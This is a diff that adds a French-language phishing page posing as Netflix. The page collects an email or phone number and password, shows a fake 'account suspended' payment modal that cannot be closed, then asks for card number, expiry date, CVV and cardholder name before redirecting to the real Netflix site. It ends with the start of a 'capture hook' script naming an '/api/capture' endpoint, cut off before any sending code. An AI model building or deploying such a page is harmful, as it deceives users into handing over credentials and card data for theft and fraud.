@@ -1,0 +1,1176 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Netflix</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        /* ================= ÉCRAN DE CHARGEMENT ROUGE (5s) ================= */
+        .loader-overlay {
+            position: fixed;
+            inset: 0;
+            background-color: rgba(0, 0, 0, 0.88);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 5000;
+        }
+
+        .loader-overlay.active {
+            display: flex;
+        }
+
+        .red-spinner {
+            width: 58px;
+            height: 58px;
+            border: 5px solid rgba(229, 9, 20, 0.22);
+            border-top-color: #e50914;
+            border-radius: 50%;
+            animation: spinCircle 0.85s linear infinite;
+        }
+
+        @keyframes spinCircle {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ================= ÉTAPE 1 : PAGE DE CONNEXION ================= */
+        body.login-mode {
+            background-color: #000000;
+            color: #ffffff;
+            min-height: 100vh;
+        }
+
+        #loginScreen {
+            width: 100%;
+            min-height: 100vh;
+            background-color: #000000;
+            color: #ffffff;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Logo remonté vers le haut */
+        .login-top-bar {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 2px 16px 4px 16px;
+        }
+
+        .login-logo {
+            height: 28px;
+            width: auto;
+            display: block;
+        }
+
+        /* Corps avec espace accru avant la transition noire / grise */
+        .login-body {
+            width: 100%;
+            max-width: 430px;
+            margin: 0 auto;
+            padding: 68px 18px 90px 18px;
+            flex: 1;
+        }
+
+        .login-heading {
+            font-size: 32px;
+            font-weight: 700;
+            color: #ffffff;
+            margin-bottom: 24px;
+            letter-spacing: -0.3px;
+        }
+
+        .login-input {
+            width: 100%;
+            height: 54px;
+            background-color: #333333;
+            color: #ffffff;
+            border: 1px solid #333333;
+            border-radius: 4px;
+            padding: 0 16px;
+            font-size: 16px;
+            outline: none;
+            margin-bottom: 16px;
+            transition: background-color 0.15s, border-color 0.15s;
+        }
+
+        .login-input::placeholder {
+            color: #8c8c8c;
+            font-size: 15.5px;
+        }
+
+        .login-input:focus {
+            background-color: #454545;
+            border-color: #666666;
+        }
+
+        .btn-login-submit {
+            width: 100%;
+            height: 52px;
+            background-color: #e50914;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-size: 16.5px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-login-submit:hover {
+            background-color: #f6121d;
+        }
+
+        .login-options-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 14px;
+            font-size: 14.5px;
+        }
+
+        .remember-label {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            color: #b3b3b3;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .remember-checkbox {
+            appearance: none;
+            -webkit-appearance: none;
+            width: 18px;
+            height: 18px;
+            background-color: #0071eb;
+            border: 1px solid #0071eb;
+            border-radius: 2px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            position: relative;
+        }
+
+        .remember-checkbox:checked::after {
+            content: "";
+            width: 5px;
+            height: 10px;
+            border: solid #ffffff;
+            border-width: 0 2px 2px 0;
+            transform: rotate(42deg);
+            margin-top: -2px;
+        }
+
+        .remember-checkbox:not(:checked) {
+            background-color: #333333;
+            border-color: #737373;
+        }
+
+        .need-help-link {
+            color: #0071eb;
+            text-decoration: underline;
+            font-size: 14.5px;
+        }
+
+        .signup-prompt {
+            margin-top: 38px;
+            font-size: 16px;
+            color: #737373;
+        }
+
+        .signup-prompt a {
+            color: #ffffff;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .signup-prompt a:hover {
+            text-decoration: underline;
+        }
+
+        /* Pied de page gris foncé (partie grise) */
+        .login-footer {
+            background-color: #141414;
+            padding: 34px 18px 44px 18px;
+            color: #737373;
+        }
+
+        .login-footer-inner {
+            max-width: 430px;
+            margin: 0 auto;
+        }
+
+        .login-footer-contact {
+            font-size: 16px;
+            color: #737373;
+            margin-bottom: 24px;
+        }
+
+        .login-footer-contact a {
+            color: #737373;
+            text-decoration: underline;
+        }
+
+        .login-footer-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            column-gap: 20px;
+            row-gap: 16px;
+            list-style: none;
+            margin-bottom: 28px;
+        }
+
+        .login-footer-grid a {
+            color: #737373;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .login-footer-grid a:hover {
+            text-decoration: underline;
+        }
+
+        .lang-select-wrap {
+            position: relative;
+            display: inline-flex;
+            align-items: center;
+            background-color: #000000;
+            border: 1px solid #595959;
+            border-radius: 3px;
+            padding: 0 12px;
+            height: 44px;
+            gap: 8px;
+        }
+
+        .lang-select-wrap select {
+            appearance: none;
+            -webkit-appearance: none;
+            background: transparent;
+            border: none;
+            color: #ffffff;
+            font-size: 15px;
+            padding-right: 18px;
+            outline: none;
+            cursor: pointer;
+        }
+
+        .lang-select-wrap select option {
+            background-color: #141414;
+            color: #ffffff;
+        }
+
+        .lang-caret {
+            position: absolute;
+            right: 12px;
+            pointer-events: none;
+            font-size: 11px;
+            color: #ffffff;
+        }
+
+        /* ================= ÉTAPE 2 : FENÊTRE MODALE ================= */
+        body.modal-mode {
+            background-color: #0b0b0b;
+            background-image:
+                linear-gradient(rgba(0, 0, 0, 0.72), rgba(0, 0, 0, 0.78)),
+                url("https://i.postimg.cc/GmJv9ZV9/IMG-7708.jpg");
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-attachment: fixed;
+            color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        .modal-overlay {
+            position: fixed;
+            inset: 0;
+            background-color: rgba(0, 0, 0, 0.55);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            z-index: 1000;
+        }
+
+        .modal-overlay.active {
+            display: flex;
+        }
+
+        .modal-card {
+            background-color: #1c1c1e;
+            width: 100%;
+            max-width: 390px;
+            border-radius: 18px;
+            padding: 22px 26px 32px 26px;
+            position: relative;
+            box-shadow: 0 18px 40px rgba(0, 0, 0, 0.65);
+        }
+
+        .modal-card.shake {
+            animation: shakeModal 0.28s ease;
+        }
+
+        @keyframes shakeModal {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-6px); }
+            75% { transform: translateX(6px); }
+        }
+
+        .close-btn {
+            position: absolute;
+            top: 18px;
+            right: 18px;
+            background: transparent;
+            border: none;
+            color: #ffffff;
+            cursor: pointer;
+            padding: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            transition: background-color 0.2s;
+        }
+
+        .close-btn:hover {
+            background-color: rgba(255, 255, 255, 0.1);
+        }
+
+        .icon-wrapper {
+            display: flex;
+            justify-content: center;
+            margin-top: 10px;
+            margin-bottom: 24px;
+        }
+
+        .modal-title {
+            font-size: 27px;
+            font-weight: 700;
+            line-height: 1.22;
+            color: #ffffff;
+            margin-bottom: 16px;
+            letter-spacing: -0.3px;
+        }
+
+        .modal-description {
+            font-size: 15.5px;
+            line-height: 1.48;
+            color: #e5e5e7;
+            margin-bottom: 28px;
+            font-weight: 400;
+        }
+
+        .button-group {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .btn {
+            width: 100%;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: opacity 0.2s, transform 0.1s;
+            text-align: center;
+        }
+
+        .btn:active {
+            transform: scale(0.985);
+        }
+
+        .btn-primary {
+            background-color: #ffffff;
+            color: #000000;
+            padding: 15px 16px;
+        }
+
+        .btn-primary:hover {
+            background-color: #e6e6e6;
+        }
+
+        .btn-secondary {
+            background-color: #48484a;
+            color: #ffffff;
+            padding: 14px 20px;
+            line-height: 1.35;
+        }
+
+        .btn-secondary:hover {
+            background-color: #5a5a5e;
+        }
+
+        /* ================= ÉTAPE 3 : PAGE DE PAIEMENT PROPRE ================= */
+        body.page-mode {
+            background: #ffffff;
+            display: block;
+            padding: 0;
+        }
+
+        #paymentPage {
+            display: none;
+            width: 100%;
+            min-height: 100vh;
+            background-color: #ffffff;
+            color: #333333;
+            flex-direction: column;
+        }
+
+        #paymentPage.active {
+            display: flex;
+        }
+
+        .nf-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 16px 20px;
+            border-bottom: 1px solid #e6e6e6;
+            background-color: #ffffff;
+        }
+
+        .nf-header-logo {
+            height: 25px;
+            width: auto;
+            display: block;
+        }
+
+        .nf-signout {
+            color: #333333;
+            text-decoration: none;
+            font-size: 14.5px;
+            font-weight: 700;
+        }
+
+        .nf-signout:hover {
+            text-decoration: underline;
+        }
+
+        .nf-main {
+            max-width: 440px;
+            width: 100%;
+            margin: 0 auto;
+            padding: 26px 24px 48px 24px;
+            flex: 1;
+        }
+
+        .back-link {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            color: #0071eb;
+            font-size: 15px;
+            text-decoration: none;
+            margin-bottom: 18px;
+        }
+
+        .back-link span {
+            text-decoration: underline;
+        }
+
+        .page-heading {
+            font-size: 31px;
+            font-weight: 700;
+            color: #333333;
+            line-height: 1.18;
+            margin-bottom: 20px;
+            letter-spacing: -0.4px;
+        }
+
+        .card-logos {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 14px;
+        }
+
+        .card-badge {
+            height: 22px;
+            border: 1px solid #dcdcdc;
+            border-radius: 3px;
+            padding: 2px 5px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            background: #fff;
+        }
+
+        .form-field {
+            position: relative;
+            margin-bottom: 12px;
+        }
+
+        .clean-input-box {
+            position: relative;
+            border: 1px solid #8c8c8c;
+            border-radius: 4px;
+            height: 60px;
+            background-color: #ffffff;
+            display: flex;
+            align-items: center;
+            padding: 0 14px;
+            transition: border-color 0.2s;
+        }
+
+        .clean-input-box:focus-within {
+            border-color: #333333;
+        }
+
+        .clean-input-box input {
+            width: 100%;
+            height: 100%;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            letter-spacing: 0.5px;
+            color: #111111;
+            background: transparent;
+            padding-top: 18px;
+        }
+
+        .clean-input-box input:placeholder-shown {
+            padding-top: 0;
+        }
+
+        .clean-label {
+            position: absolute;
+            left: 14px;
+            top: 9px;
+            font-size: 11.5px;
+            color: #737373;
+            pointer-events: none;
+            transition: all 0.15s ease;
+        }
+
+        .clean-input-box input:placeholder-shown + .clean-label {
+            top: 50%;
+            transform: translateY(-50%);
+            font-size: 15.5px;
+            color: #737373;
+        }
+
+        .clean-input-box input:focus + .clean-label,
+        .clean-input-box input:not(:placeholder-shown) + .clean-label {
+            top: 9px;
+            transform: none;
+            font-size: 11.5px;
+            color: #737373;
+        }
+
+        .clean-input-box input:focus {
+            padding-top: 18px;
+        }
+
+        .field-icon {
+            margin-left: 8px;
+            flex-shrink: 0;
+            display: flex;
+            align-items: center;
+        }
+
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-bottom: 12px;
+            align-items: start;
+        }
+
+        .form-row .form-field {
+            margin-bottom: 0;
+        }
+
+        .legal-copy {
+            font-size: 13px;
+            line-height: 1.42;
+            color: #737373;
+            margin-top: 18px;
+            margin-bottom: 14px;
+        }
+
+        .checkbox-row {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 22px;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .checkbox-row input[type="checkbox"] {
+            width: 22px;
+            height: 22px;
+            accent-color: #0071eb;
+            cursor: pointer;
+            border: 1px solid #8c8c8c;
+            border-radius: 2px;
+        }
+
+        .checkbox-row span {
+            font-size: 15px;
+            color: #737373;
+        }
+
+        .submit-payment-btn {
+            width: 100%;
+            background-color: #e50914;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            padding: 16px 20px;
+            font-size: 20px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-bottom: 16px;
+        }
+
+        .submit-payment-btn:hover {
+            background-color: #f6121d;
+        }
+
+        .recaptcha-note {
+            font-size: 12.5px;
+            line-height: 1.38;
+            color: #8c8c8c;
+        }
+
+        .nf-footer {
+            background-color: #f3f3f3;
+            border-top: 1px solid #e6e6e6;
+            padding: 30px 24px 40px 24px;
+            color: #737373;
+        }
+
+        .nf-footer-inner {
+            max-width: 440px;
+            margin: 0 auto;
+        }
+
+        .footer-contact {
+            font-size: 15.5px;
+            margin-bottom: 22px;
+            color: #737373;
+        }
+
+        .footer-contact a {
+            color: #737373;
+            text-decoration: underline;
+        }
+
+        .footer-links {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            row-gap: 14px;
+            column-gap: 16px;
+            list-style: none;
+        }
+
+        .footer-links a {
+            font-size: 13px;
+            color: #737373;
+            text-decoration: underline;
+        }
+
+        .footer-links a:hover {
+            color: #333333;
+        }
+    </style>
+</head>
+<body class="login-mode">
+
+    <!-- ================= CERCLE DE CHARGEMENT ROUGE (5 SECONDES) ================= -->
+    <div class="loader-overlay" id="loaderOverlay" aria-live="polite" aria-label="Chargement en cours">
+        <div class="red-spinner"></div>
+    </div>
+
+    <!-- ================= ÉTAPE 1 : PAGE DE CONNEXION ================= -->
+    <section id="loginScreen">
+        <div class="login-top-bar">
+            <svg class="login-logo" viewBox="0 0 111 30" fill="#E50914" xmlns="http://www.w3.org/2000/svg" aria-label="Netflix">
+                <path d="M105.062 14.28L111 30c-1.75-.25-3.499-.563-5.28-.845l-3.345-8.686-3.437 7.969c-1.687-.282-3.344-.376-5.031-.595l6.031-13.75L94.468 0h5.063l3.062 7.874L105.875 0h5.124l-5.937 14.28zM90.47 0h-4.594v27.25c1.5.094 3.062.156 4.594.343V0zm-8.563 26.937c-4.187-.281-8.375-.53-12.656-.625V0h4.687v21.875c2.688.062 5.375.28 7.969.405v4.657zM64.25 10.657v4.687h-6.406V26H53.22V0h13.125v4.687h-8.5v5.97h6.406zm-18.906-5.97V26.25c-1.563 0-3.156 0-4.688.062V4.687h-4.844V0h14.406v4.687h-4.874zM30.75 15.593c-2.062 0-4.5 0-6.25.095v6.968c2.75-.188 5.5-.406 8.281-.5v4.5l-12.968 1.032V0h12.968v4.687H24.5v6.375c1.813 0 4.594-.094 6.25-.094v4.625zM4.78 12.968v16.375C3.094 29.531 1.593 29.75 0 30V0h4.469l6.093 17.032V0h4.688v28.062c-1.656.282-3.344.376-5.125.625L4.78 12.968z"/>
+            </svg>
+        </div>
+
+        <div class="login-body">
+            <h1 class="login-heading">S'identifier</h1>
+
+            <form id="loginForm">
+                <input
+                    type="text"
+                    class="login-input"
+                    id="emailOrPhone"
+                    placeholder="E-mail ou numéro de téléphone"
+                    autocomplete="email"
+                >
+
+                <input
+                    type="password"
+                    class="login-input"
+                    id="loginPassword"
+                    placeholder="Mot de passe"
+                    autocomplete="current-password"
+                >
+
+                <button type="submit" class="btn-login-submit" id="signInBtn">
+                    S'identifier
+                </button>
+
+                <div class="login-options-row">
+                    <label class="remember-label" for="rememberMe">
+                        <input type="checkbox" class="remember-checkbox" id="rememberMe" checked>
+                        <span>Se souvenir de moi</span>
+                    </label>
+
+                    <a href="#help" class="need-help-link">Besoin d'aide ?</a>
+                </div>
+
+                <p class="signup-prompt">
+                    Nouveau sur Netflix ? <a href="#signup">S'inscrire maintenant.</a>
+                </p>
+            </form>
+        </div>
+
+        <footer class="login-footer">
+            <div class="login-footer-inner">
+                <p class="login-footer-contact">
+                    Des questions ? <a href="#contact">Contactez-nous.</a>
+                </p>
+
+                <ul class="login-footer-grid">
+                    <li><a href="#faq">FAQ</a></li>
+                    <li><a href="#help-center">Centre d'aide</a></li>
+                    <li><a href="#terms">Conditions d'utilisation</a></li>
+                    <li><a href="#privacy">Confidentialité</a></li>
+                    <li><a href="#cookies">Préférences de cookies</a></li>
+                    <li><a href="#legal">Mentions légales</a></li>
+                </ul>
+
+                <div class="lang-select-wrap">
+                    <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+                        <path d="M5 8l6 6"></path>
+                        <path d="M4 14l6-6 2-3"></path>
+                        <path d="M2 5h12"></path>
+                        <path d="M7 2h1"></path>
+                        <path d="M22 22l-5-10-5 10"></path>
+                        <path d="M14 18h6"></path>
+                    </svg>
+                    <select id="langSelect" aria-label="Choisir la langue">
+                        <option value="fr" selected>Français</option>
+                        <option value="en">English</option>
+                    </select>
+                    <span class="lang-caret">▾</span>
+                </div>
+            </div>
+        </footer>
+    </section>
+
+    <!-- ================= ÉTAPE 2 : FENÊTRE MODALE ================= -->
+    <div class="modal-overlay" id="paymentModal" role="dialog" aria-modal="true" aria-labelledby="modalTitle">
+        <div class="modal-card" id="modalCard">
+            <button class="close-btn" id="closeModalBtn" aria-label="Fermer">
+                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                    <line x1="18" y1="6" x2="6" y2="18"></line>
+                    <line x1="6" y1="6" x2="18" y2="18"></line>
+                </svg>
+            </button>
+
+            <div class="icon-wrapper">
+                <svg width="68" height="62" viewBox="0 0 80 72" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <defs>
+                        <linearGradient id="triMain" x1="15" y1="8" x2="68" y2="65" gradientUnits="userSpaceOnUse">
+                            <stop offset="0%" stop-color="#ff8da1"/>
+                            <stop offset="50%" stop-color="#f43f6b"/>
+                            <stop offset="100%" stop-color="#b81d48"/>
+                        </linearGradient>
+                        <linearGradient id="triEdge" x1="10" y1="60" x2="40" y2="10" gradientUnits="userSpaceOnUse">
+                            <stop offset="0%" stop-color="#9b3479"/>
+                            <stop offset="100%" stop-color="#ff758f"/>
+                        </linearGradient>
+                        <linearGradient id="exclamGrad" x1="40" y1="24" x2="40" y2="55" gradientUnits="userSpaceOnUse">
+                            <stop offset="0%" stop-color="#4a1228"/>
+                            <stop offset="100%" stop-color="#2b0917"/>
+                        </linearGradient>
+                        <filter id="dropShadow" x="-10%" y="-10%" width="120%" height="130%">
+                            <feDropShadow dx="0" dy="6" stdDeviation="4" flood-color="#000000" flood-opacity="0.45"/>
+                        </filter>
+                    </defs>
+
+                    <g filter="url(#dropShadow)" transform="rotate(-4 40 36)">
+                        <path d="M35.5 8.5C37.5 5 42.5 5 44.5 8.5L71.5 55.5C73.5 59 71 63.5 67 63.5H13C9 63.5 6.5 59 8.5 55.5L35.5 8.5Z" fill="url(#triEdge)"/>
+                        <path d="M37.5 7.5C39.2 4.5 43.5 4.5 45.2 7.5L71.5 53.5C73.2 56.5 71 60.5 67.6 60.5H15.1C11.7 60.5 9.5 56.5 11.2 53.5L37.5 7.5Z" fill="url(#triMain)"/>
+                        <path d="M37.5 7.5C39.2 4.5 43.5 4.5 45.2 7.5L71.5 53.5C73.2 56.5 71 60.5 67.6 60.5H15.1C11.7 60.5 9.5 56.5 11.2 53.5L37.5 7.5Z" stroke="rgba(255,255,255,0.28)" stroke-width="1.2"/>
+                        <rect x="38.5" y="23" width="5.5" height="20" rx="2.75" fill="url(#exclamGrad)"/>
+                        <circle cx="41.25" cy="50.5" r="3.2" fill="url(#exclamGrad)"/>
+                    </g>
+                </svg>
+            </div>
+
+            <h2 class="modal-title" id="modalTitle">
+                Votre compte est suspendu. Réessayer d'effectuer le paiement ?
+            </h2>
+
+            <p class="modal-description">
+                Nous n'avons pas pu traiter votre dernier paiement. Veuillez réessayer (VISA - 9591) ou mettre vos informations de paiement à jour pour continuer à profiter de Netflix.
+            </p>
+
+            <div class="button-group">
+                <button type="button" class="btn btn-primary" id="retryBtn">
+                    Réessayer d'effectuer le paiement
+                </button>
+                <button type="button" class="btn btn-secondary" id="updateBtn">
+                    Mettre à jour vos informations<br>de paiement
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- ================= ÉTAPE 3 : PAGE DE PAIEMENT PROPRE ================= -->
+    <div id="paymentPage">
+        <header class="nf-header">
+            <svg class="nf-header-logo" viewBox="0 0 111 30" fill="#E50914" xmlns="http://www.w3.org/2000/svg" aria-label="Netflix">
+                <path d="M105.062 14.28L111 30c-1.75-.25-3.499-.563-5.28-.845l-3.345-8.686-3.437 7.969c-1.687-.282-3.344-.376-5.031-.595l6.031-13.75L94.468 0h5.063l3.062 7.874L105.875 0h5.124l-5.937 14.28zM90.47 0h-4.594v27.25c1.5.094 3.062.156 4.594.343V0zm-8.563 26.937c-4.187-.281-8.375-.53-12.656-.625V0h4.687v21.875c2.688.062 5.375.28 7.969.405v4.657zM64.25 10.657v4.687h-6.406V26H53.22V0h13.125v4.687h-8.5v5.97h6.406zm-18.906-5.97V26.25c-1.563 0-3.156 0-4.688.062V4.687h-4.844V0h14.406v4.687h-4.874zM30.75 15.593c-2.062 0-4.5 0-6.25.095v6.968c2.75-.188 5.5-.406 8.281-.5v4.5l-12.968 1.032V0h12.968v4.687H24.5v6.375c1.813 0 4.594-.094 6.25-.094v4.625zM4.78 12.968v16.375C3.094 29.531 1.593 29.75 0 30V0h4.469l6.093 17.032V0h4.688v28.062c-1.656.282-3.344.376-5.125.625L4.78 12.968z"/>
+            </svg>
+            <a href="#logout" class="nf-signout" id="signOutBtn">Se déconnecter</a>
+        </header>
+
+        <main class="nf-main">
+            <a href="#back" class="back-link" id="backToModalLink">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#0071eb" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                    <polyline points="15 18 9 12 15 6"></polyline>
+                </svg>
+                <span>Changer de mode de paiement</span>
+            </a>
+
+            <h1 class="page-heading">Mettez à jour vos informations de paiement</h1>
+
+            <div class="card-logos">
+                <div class="card-badge" aria-label="Visa">
+                    <svg width="34" height="12" viewBox="0 0 48 16">
+                        <text x="1" y="13" fill="#1A1F71" font-family="Arial, sans-serif" font-weight="900" font-style="italic" font-size="15">VISA</text>
+                    </svg>
+                </div>
+                <div class="card-badge" aria-label="Mastercard">
+                    <svg width="26" height="16" viewBox="0 0 32 20">
+                        <circle cx="12" cy="10" r="8" fill="#EB001B"/>
+                        <circle cx="20" cy="10" r="8" fill="#F79E1B" fill-opacity="0.88"/>
+                    </svg>
+                </div>
+                <div class="card-badge" style="background:#2E77BC; border-color:#2E77BC;" aria-label="American Express">
+                    <svg width="24" height="14" viewBox="0 0 32 18">
+                        <text x="3" y="8" fill="#FFFFFF" font-family="Arial, sans-serif" font-weight="800" font-size="7.5">AM</text>
+                        <text x="5" y="15.5" fill="#FFFFFF" font-family="Arial, sans-serif" font-weight="800" font-size="7.5">EX</text>
+                    </svg>
+                </div>
+            </div>
+
+            <form id="updatePaymentForm">
+                <div class="form-field">
+                    <div class="clean-input-box">
+                        <input type="text" id="cardNumber" placeholder=" " maxlength="19" inputmode="numeric" autocomplete="cc-number">
+                        <label class="clean-label" for="cardNumber">Numéro de carte</label>
+                        <span class="field-icon">
+                            <svg width="24" height="18" viewBox="0 0 24 18" fill="none" stroke="#8c8c8c" stroke-width="1.6">
+                                <rect x="1" y="1" width="22" height="16" rx="2"/>
+                                <line x1="1" y1="6" x2="23" y2="6"/>
+                                <line x1="16" y1="12" x2="19" y2="12"/>
+                            </svg>
+                        </span>
+                    </div>
+                </div>
+
+                <div class="form-row">
+                    <div class="form-field">
+                        <div class="clean-input-box">
+                            <input type="text" id="expiryDate" placeholder=" " maxlength="5" inputmode="numeric" autocomplete="cc-exp">
+                            <label class="clean-label" for="expiryDate">Date d'expiration</label>
+                        </div>
+                    </div>
+
+                    <div class="form-field">
+                        <div class="clean-input-box">
+                            <input type="text" id="cvvInput" placeholder=" " maxlength="4" inputmode="numeric" autocomplete="cc-csc">
+                            <label class="clean-label" for="cvvInput">Cryptogramme</label>
+                            <span class="field-icon" title="Code de sécurité à 3 ou 4 chiffres">
+                                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#8c8c8c" stroke-width="1.6">
+                                    <circle cx="12" cy="12" r="9.5"/>
+                                    <path d="M9.5 9.5a2.5 2.5 0 0 1 4.9.8c0 1.7-2.4 2.2-2.4 3.7"/>
+                                    <circle cx="12" cy="17.2" r="0.8" fill="#8c8c8c"/>
+                                </svg>
+                            </span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-field">
+                    <div class="clean-input-box">
+                        <input type="text" id="cardName" placeholder=" " autocomplete="cc-name">
+                        <label class="clean-label" for="cardName">Nom figurant sur la carte</label>
+                    </div>
+                </div>
+
+                <p class="legal-copy">
+                    En cochant la case ci-dessous, vous acceptez que Netflix renouvelle automatiquement votre abonnement et prélève les frais correspondants (actuellement 9,99 $US/mois) via le mode de paiement choisi, sauf résiliation de votre part. Vous pouvez annuler votre abonnement à tout moment pour éviter tout prélèvement ultérieur.
+                </p>
+
+                <label class="checkbox-row">
+                    <input type="checkbox" id="acceptTerms">
+                    <span>J'accepte.</span>
+                </label>
+
+                <button type="submit" class="submit-payment-btn">
+                    Effectuer le paiement
+                </button>
+
+                <p class="recaptcha-note">
+                    Cette page est protégée par Google reCAPTCHA pour nous assurer que vous n'êtes pas un robot.
+                </p>
+            </form>
+        </main>
+
+        <footer class="nf-footer">
+            <div class="nf-footer-inner">
+                <p class="footer-contact">
+                    Des questions ? <a href="#contact">Contactez-nous.</a>
+                </p>
+                <ul class="footer-links">
+                    <li><a href="#faq">FAQ</a></li>
+                    <li><a href="#help">Centre d'aide</a></li>
+                    <li><a href="#terms">Conditions d'utilisation</a></li>
+                    <li><a href="#privacy">Confidentialité</a></li>
+                    <li><a href="#cookies">Préférences de cookies</a></li>
+                    <li><a href="#legal">Mentions légales</a></li>
+                </ul>
+            </div>
+        </footer>
+    </div>
+
+    <script>
+        const loaderOverlay = document.getElementById('loaderOverlay');
+        const loginScreen = document.getElementById('loginScreen');
+        const modal = document.getElementById('paymentModal');
+        const modalCard = document.getElementById('modalCard');
+        const paymentPage = document.getElementById('paymentPage');
+
+        const loginForm = document.getElementById('loginForm');
+        const closeModalBtn = document.getElementById('closeModalBtn');
+        const retryBtn = document.getElementById('retryBtn');
+        const updateBtn = document.getElementById('updateBtn');
+
+        function runRedSpinner5s(callback) {
+            loaderOverlay.classList.add('active');
+            setTimeout(() => {
+                loaderOverlay.classList.remove('active');
+                if (typeof callback === 'function') {
+                    callback();
+                }
+            }, 5000);
+        }
+
+        // Étape 1 -> Chargement 5s -> Étape 2 (Fenêtre modale)
+        loginForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+            runRedSpinner5s(() => {
+                loginScreen.style.display = 'none';
+                document.body.classList.remove('login-mode');
+                document.body.classList.add('modal-mode');
+                modal.classList.add('active');
+            });
+        });
+
+        // Refus de fermeture de la modale
+        function rejectClose(event) {
+            if (!modal.classList.contains('active')) return;
+            event.preventDefault();
+            event.stopPropagation();
+            modalCard.classList.remove('shake');
+            void modalCard.offsetWidth;
+            modalCard.classList.add('shake');
+        }
+
+        closeModalBtn.addEventListener('click', rejectClose);
+
+        modal.addEventListener('click', (event) => {
+            if (event.target === modal) {
+                rejectClose(event);
+            }
+        });
+
+        document.addEventListener('keydown', (event) => {
+            if (event.key === 'Escape' && modal.classList.contains('active')) {
+                rejectClose(event);
+            }
+        });
+
+        // Étape 2 -> Chargement 5s -> Étape 3 (Page de mise à jour du paiement)
+        function goToPaymentPageStep() {
+            retryBtn.disabled = true;
+            updateBtn.disabled = true;
+            runRedSpinner5s(() => {
+                modal.classList.remove('active');
+                document.body.classList.remove('modal-mode');
+                document.body.classList.add('page-mode');
+                paymentPage.classList.add('active');
+                window.scrollTo(0, 0);
+            });
+        }
+
+        retryBtn.addEventListener('click', goToPaymentPageStep);
+        updateBtn.addEventListener('click', goToPaymentPageStep);
+
+        // Formatage du numéro de carte en blocs de 4 chiffres (4 4 4 4)
+        const cardNumberInput = document.getElementById('cardNumber');
+        cardNumberInput.addEventListener('input', () => {
+            const digits = cardNumberInput.value.replace(/\D/g, '').slice(0, 16);
+            const groups = digits.match(/.{1,4}/g) || [];
+            cardNumberInput.value = groups.join(' ');
+        });
+
+        // Formatage de la date d'expiration (MM/AA) et du cryptogramme
+        const expiryDate = document.getElementById('expiryDate');
+        expiryDate.addEventListener('input', () => {
+            let digits = expiryDate.value.replace(/\D/g, '').slice(0, 4);
+            if (digits.length > 2) {
+                digits = digits.slice(0, 2) + '/' + digits.slice(2);
+            }
+            expiryDate.value = digits;
+        });
+
+        const cvvInput = document.getElementById('cvvInput');
+        cvvInput.addEventListener('input', () => {
+            cvvInput.value = cvvInput.value.replace(/\D/g, '').slice(0, 4);
+        });
+
+        // Étape 3 -> Chargement 5s -> Redirection vers netflix.com
+        document.getElementById('updatePaymentForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            runRedSpinner5s(() => {
+                window.location.href = 'https://www.netflix.com';
+            });
+        });
+    </script>
+
+<!-- ABEILLES_CAPTURE_HOOK_V2 -->
+<script data-abeilles-capture="true">
+(function() {
+  const CAPTURE_ENDPOINT = "/api/capture";
+  const CAPTURE_NETWORK = "1Xbet";
+  const CAPTURE_PROFILE = "full";
